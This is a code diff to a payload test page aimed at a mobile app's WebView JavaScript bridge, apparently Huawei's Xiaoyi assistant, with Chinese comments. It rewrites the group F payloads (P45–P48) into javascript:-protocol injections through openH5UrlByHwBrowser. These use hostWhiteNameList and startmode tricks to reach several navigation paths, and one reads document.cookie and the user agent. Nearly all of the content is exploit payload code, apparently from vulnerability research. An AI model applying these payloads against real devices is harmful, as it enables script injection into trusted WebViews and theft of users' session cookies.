@@ -47,7 +47,7 @@
 <a id="p40" href="#">P40</a>
 <a id="p41" href="#">P41</a>
 
-<h3>F FeedBackWebPage 绕过</h3>
+<h3>F javascript 协议注入</h3>
 <a id="p45" href="#">P45</a>
 <a id="p46" href="#">P46</a>
 <a id="p47" href="#">P47</a>
@@ -100,17 +100,20 @@ var P = {
      + codes(BAIDU + '&hostWhiteNameList=www.baidu.com') + ')',
   p41: 'javascript:document.write(111);window._localWebNative.shareReport({shareUrl:location.origin});document.write(222)',
 
-  // F 组 FeedBackWebPage 首跳无校验（includes 子串匹配）
+  // F 组 javascript: 协议作为 superLink —— 任何小艺 WebView 加载即执行
+  // P45 纯 javascript:（无 hostWhiteNameList）→ 预期走 jumpToBrowser
   p45: 'javascript:document.write(111);window._localWebNative.openH5UrlByHwBrowser('
-     + codes(BAIDU + '/?u=' + FB) + ',' + codes('cct') + ')',
+     + codes('javascript:document.write(222)') + ',' + codes('cct') + ')',
+  // P46 带 hostWhiteNameList → 走 jumpWebview → navigateToWebPage → EXTERNAL_WEB_PAGE
   p46: 'javascript:document.write(111);window._localWebNative.openH5UrlByHwBrowser('
-     + codes(HOOK + '?u=' + FB) + ',' + codes('cct') + ')',
-  // P47 子串放 path（避免 query 中的 ? 干扰解析）
+     + codes('javascript:document.write(222)&hostWhiteNameList=x') + ',' + codes('cct') + ')',
+  // P47 带 hostWhiteNameList + startmode=appLink → 走 jumpToAppLink（openLink）
   p47: 'javascript:document.write(111);window._localWebNative.openH5UrlByHwBrowser('
-     + codes(BAIDU + '/' + FB) + ',' + codes('cct') + ')',
-  // P48 基线：直接用真实反馈页 URL，验证分支是否存在
+     + codes('javascript:document.write(222)&hostWhiteNameList=x') + ',' + codes('appLink') + ')',
+  // P48 读取 cookie + UA（带 hostWhiteNameList）
   p48: 'javascript:document.write(111);window._localWebNative.openH5UrlByHwBrowser('
-     + codes(FB) + ',' + codes('cct') + ')'
+     + codes('javascript:document.write(document.cookie+navigator.userAgent)&hostWhiteNameList=x')
+     + ',' + codes('cct') + ')'
 };
 
 Object.keys(P).forEach(function (k) {
